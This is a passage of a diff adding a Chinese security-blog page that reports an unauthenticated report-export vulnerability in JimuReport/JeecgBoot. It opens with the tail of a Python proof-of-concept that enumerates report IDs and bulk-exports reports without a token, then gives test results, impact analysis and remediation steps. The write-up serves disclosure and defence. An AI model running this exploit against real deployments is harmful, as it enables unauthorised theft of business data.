+                    help=&quot;批量导出/枚举输出目录, 默认 poc_output&quot;)
+    ap.add_argument(&quot;--enum-start&quot;, type=int, default=None, help=&quot;枚举报表 ID 起始(含)&quot;)
+    ap.add_argument(&quot;--enum-end&quot;, type=int, default=None, help=&quot;枚举报表 ID 结束(含)&quot;)
+    ap.add_argument(&quot;--sleep&quot;, type=float, default=0.2,
+                    help=&quot;批量/枚举间隔秒, 默认 0.2&quot;)
+    ap.add_argument(&quot;--timeout&quot;, type=int, default=120,
+                    help=&quot;单次导出请求超时秒, 默认 120&quot;)
+    ap.add_argument(&quot;--insecure&quot;, action=&quot;store_true&quot;, help=&quot;跳过 HTTPS 证书校验&quot;)
+    args = ap.parse_args()
+
+    base = args.url.rstrip(&quot;/&quot;)
+    print(&quot;=== test JimuReport 未授权导出 PoC ===&quot;)
+    print(&quot;[*] 目标: %s&quot; % base)
+
+    if args.check:
+        return 0 if fingerprint(base, args.insecure) else 1
+
+    if args.list_ids:
+        records = list_templates(base, args.insecure, ids_out=args.ids_out)
+        return 0 if records else 1
+
+    ids = load_ids(args)
+    if ids is not None:
+        ok = batch_export(base, ids, args.type, args.out_dir, args.extract_dir,
+                          args.insecure, args.timeout, args.sleep)
+        return 0 if ok &gt; 0 else 1
+
+    if args.enum_start is not None or args.enum_end is not None:
+        s = args.enum_start if args.enum_start is not None else 1
+        e = args.enum_end if args.enum_end is not None else s
+        enum_ids(base, s, e, args.type, args.out_dir, args.insecure, args.sleep)
+        return 0
+
+    ok, _ = export_report(base, args.id, args.type, out_path=args.out,
+                          extract_dir=args.extract_dir, insecure=args.insecure,
+                          timeout=args.timeout)
+    return 0 if ok else 1
+
+
+if __name__ == &quot;__main__&quot;:
+    sys.exit(main())</code></pre></figure>
+<h2 id="6-本地验证结果2026-08-17-实测">6. 本地验证结果（2026-08-17 实测）<a class="anchor" href="#6-本地验证结果2026-08-17-实测" aria-hidden="true">#</a></h2>
+<div class="table-wrap"><table><thead><tr><th>测试项</th><th>结果</th></tr></thead><tbody><tr><td>无 token POST 空 JSON</td><td>200，业务错误“请选择需要导出的报表”</td></tr><tr><td>无 token GET <code>/sys/user/list</code>（对照）</td><td>401</td></tr><tr><td>无 token 完整导出</td><td>200，ZIP 27,829 字节</td></tr><tr><td>ZIP 内容</td><td><code>20260817155121M8Q7VU/1_测试报表0730.pdf</code>（28,640 字节，可正常解压）</td></tr><tr><td>导出日志</td><td><code>jimu_report_export_log</code> 记录 status=success，download_path=F:\codeAudit\jmreport_export&lt;batchNo&gt;.zip</td></tr><tr><td>证据文件</td><td><code>F:\codeAudit\jmreport_export\unauth_export_proof.zip</code>、<code>F:\codeAudit\jmreport_export\proof_extracted.pdf</code></td></tr></tbody></table></div>
+<h2 id="7-危害分析">7. 危害分析<a class="anchor" href="#7-危害分析" aria-hidden="true">#</a></h2>
+<ol><li><strong>报表数据泄露（核心）</strong>：枚举/已知报表 ID 即可导出任意报表及其 SQL 查询结果，真实业务下即敏感数据泄露。</li><li><strong>报表模板与数据源信息泄露</strong>：模板含 SQL、字段结构及数据源配置。</li><li><strong>触发内部数据源查询</strong>：报表数据集可指向系统内配置的数据源，形成内部数据访问面。</li><li><strong>资源消耗/DoS</strong>：高频调用或批量 reportIds 造成数据库与磁盘压力，生成文件可填满磁盘。</li><li><strong>邮件滥用</strong>：<code>receiverEmail</code> 参数可让服务器向任意邮箱发送附件（配置 SMTP 时）。</li><li><strong>文件写入风险</strong>：<code>fileSyncPath</code> 与导出路径若校验不严，存在任意文件写入/WebShell 升级可能（取决于部署）。</li></ol>
+<h2 id="8-修复建议">8. 修复建议<a class="anchor" href="#8-修复建议" aria-hidden="true">#</a></h2>
+<p>按优先级：</p>
+<ol><li><strong>P0</strong>：将 <code>/jmreport/**</code> 从 Shiro <code>anon</code> 中移除，接入统一登录鉴权；在反向代理/WAF 层封锁 <code>/jmreport/auto/export</code>、<code>/jmreport/excelQueryByTemplate</code> 等免登录端点。</li><li><strong>P0</strong>：升级 JimuReport 至修复版本（官方仓库当前无 2.5.1，需跟进；2.5.0 为存在缺陷版本）。</li><li><strong>P1</strong>：<code>auto/export</code> 增加调用方认证（如 API Key/签名），且按报表归属做数据权限校验。</li><li><strong>P1</strong>：限制 <code>receiverEmail</code>、<code>fileSyncPath</code> 为目标白名单，导出目录隔离并控制产物大小/数量。</li><li><strong>P2</strong>：对导出接口做限流与审计，监控异常枚举行为。</li></ol>
+<h2 id="9-附注">9. 附注<a class="anchor" href="#9-附注" aria-hidden="true">#</a></h2>
+<ul><li>官方演示站 <code>https://boot3.jeecg.com/</code>（后端 <code>https://api3.boot.jeecg.com/jeecgboot</code>，版本同为 3.9.3）对<strong>所有请求</strong>（含 login/验证码）返回 401 <code>token为空</code>，其前方存在网关级统一鉴权，属运维层缓解，<strong>并非代码修复</strong>；默认部署（无此类网关）下本漏洞依然可利用。</li><li>前端（jeecgboot-vue3）无 <code>/jmreport/auto/export</code> 路由或调用代码，该接口为 API/自动化专用通道，更说明其不应匿名暴露。</li></ul>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="mil8q6bqymuo3meq.html"><span>← 更新一篇</span><b>img</b></a><a class="pager-item next" href="oq4w1rxge1qruyn5.html"><span>更早一篇 →</span><b>JeecgBoot安全审计报告_白盒漏洞挖掘思路_2026-08-17</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#1-漏洞概述">1. 漏洞概述</a></li><li class="toc-l2"><a href="#2-漏洞原理">2. 漏洞原理</a></li><li class="toc-l3"><a href="#21-鉴权链路的三个缺口">2.1 鉴权链路的三个缺口</a></li><li class="toc-l3"><a href="#22-请求体模型反编译确认">2.2 请求体模型（反编译确认）</a></li><li class="toc-l3"><a href="#23-服务端校验链反编译确认">2.3 服务端校验链（反编译确认）</a></li><li class="toc-l2"><a href="#3-复现环境">3. 复现环境</a></li><li class="toc-l2"><a href="#4-复现步骤">4. 复现步骤</a></li><li class="toc-l3"><a href="#报表id导出">报表ID导出</a></li><li class="toc-l3"><a href="#步骤一指纹确认未认证">步骤一：指纹确认（未认证）</a></li><li class="toc-l3"><a href="#步骤二构造导出请求核心-poc">步骤二：构造导出请求（核心 PoC）</a></li><li class="toc-l3"><a href="#步骤三保存并验证文件">步骤三：保存并验证文件</a></li><li class="toc-l2"><a href="#5-poc">5. Poc</a></li><li class="toc-l3"><a href="#51-python">5.1 python</a></li><li class="toc-l2"><a href="#6-本地验证结果2026-08-17-实测">6. 本地验证结果（2026-08-17 实测）</a></li><li class="toc-l2"><a href="#7-危害分析">7. 危害分析</a></li><li class="toc-l2"><a href="#8-修复建议">8. 修复建议</a></li><li class="toc-l2"><a href="#9-附注">9. 附注</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
